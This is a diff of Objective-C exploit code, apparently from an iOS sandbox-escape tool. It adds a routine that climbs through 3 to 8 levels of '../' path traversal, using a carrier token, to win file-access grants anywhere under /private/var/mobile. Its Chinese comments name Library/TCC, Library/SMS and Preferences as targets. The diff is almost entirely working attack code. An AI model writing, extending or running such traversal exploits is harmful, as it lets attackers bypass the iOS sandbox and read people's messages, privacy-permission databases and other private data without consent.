@@ -1272,9 +1272,52 @@ static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString 
     return row;
 }
 
+NSDictionary *hd_photos_item(NSString *item, NSString *expectedPath) {
+    if (!gProxy) {
+        NSDictionary *c = hd_connect();
+        if (![c[@"ok"] boolValue]) return @{ @"ok": @NO, @"item": item ?: @"", @"error": @"connect failed" };
+    }
+    NSData *carrier = nil;
+    NSString *blob = nil, *domain = nil;
+    if (!FPCarrier(&carrier, &blob, &domain)) return @{ @"ok": @NO, @"item": item ?: @"", @"error": @"no carrier" };
+
+    NSString *canonical = expectedPath.length
+        ? NormalizedPrivatePath([expectedPath stringByStandardizingPath]) : nil;
+    NSMutableDictionary *row = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+    row[@"item"] = item ?: @"";
+    row[@"ok"] = @([row[@"state"] isEqualToString:@"wrapper"] &&
+                   (!canonical.length || [row[@"urlMatches"] boolValue]) &&
+                   [row[@"afterOpenError"] intValue] == 0);
+    return row;
+}
+
+/// 任意 /private/var/mobile 下的路径：从浅到深试穿越层数，第一份真的解析到目标且
+/// 解析后 open() 通过的扩展就用它。
+static NSDictionary *ClimbGrant(NSData *carrier, NSString *blob, NSString *relative, NSString *canonical) {
+    NSMutableDictionary *fallback = nil;
+    for (int n = 3; n <= 8; n++) {
+        NSMutableString *item = [NSMutableString string];
+        for (int i = 0; i < n; i++) [item appendString:@"../"];
+        [item appendString:relative];
+        NSMutableDictionary *row = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+        BOOL urlMatches = [row[@"urlMatches"] boolValue];
+        BOOL opened = [row[@"afterOpenError"] intValue] == 0;
+        L(@"photos climb n=%d item=%@ -> url=%@ scope=%luB class=%@ afterOpen=%@",
+          n, item, row[@"url"], (unsigned long)[row[@"tokenBytes"] unsignedIntegerValue],
+          row[@"tokenClass"], opened ? @"0" : @(row[@"afterOpenError"]));
+        row[@"item"] = item;
+        row[@"climb"] = @(n);
+        row[@"ok"] = @([row[@"state"] isEqualToString:@"wrapper"] && urlMatches && opened);
+        if ([row[@"ok"] boolValue]) return row;
+        if (!fallback && [row[@"state"] isEqualToString:@"wrapper"]) fallback = row;
+    }
+    return fallback ?: @{ @"ok": @NO, @"error": @"no climb resolved", @"item": relative };
+}
+
 NSDictionary *hd_photos_grant(NSString *path) {
     NSString *mediaRoot = @"/private/var/mobile/Media";
     NSString *containersRoot = @"/private/var/mobile/Containers";
+    NSString *mobileRoot = @"/private/var/mobile";
     NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
     if (!gProxy) hd_connect();
     NSData *carrier = nil;
@@ -1289,11 +1332,17 @@ NSDictionary *hd_photos_grant(NSString *path) {
             item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
     } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
         item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
+    } else if ([canonical hasPrefix:[mobileRoot stringByAppendingString:@"/"]]) {
+        // 其余 /private/var/mobile/... （Library/TCC、Library/SMS、Preferences 等）：
+        // 相对 /private/var/mobile 的路径 + 逐层试探穿越。
+        NSString *relative = [canonical substringFromIndex:mobileRoot.length + 1];
+        return ClimbGrant(carrier, blob, relative, canonical);
     } else {
-        return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile/Media or /private/var/mobile/Containers" };
+        return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile" };
     }
 
     NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+    result[@"item"] = item;
     result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
                       [result[@"urlMatches"] boolValue] && [result[@"afterOpenError"] intValue] == 0);
     return result;
